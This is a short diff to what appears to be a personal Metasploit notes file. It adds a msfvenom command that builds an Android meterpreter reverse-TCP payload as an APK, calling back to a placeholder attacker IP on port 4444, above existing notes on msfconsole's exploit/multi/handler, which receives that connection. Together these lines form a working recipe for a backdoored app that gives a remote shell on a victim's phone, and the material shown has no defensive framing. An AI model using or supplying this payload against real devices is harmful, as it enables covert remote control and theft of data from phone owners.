@@ -1,3 +1,5 @@
+`msfvenom -p android/meterpreter/reverse_tcp LHOST=<ip> LPORT=4444 -o apk name.apk`
+
 # msfconsole
 
 - use exploit/multi/handler
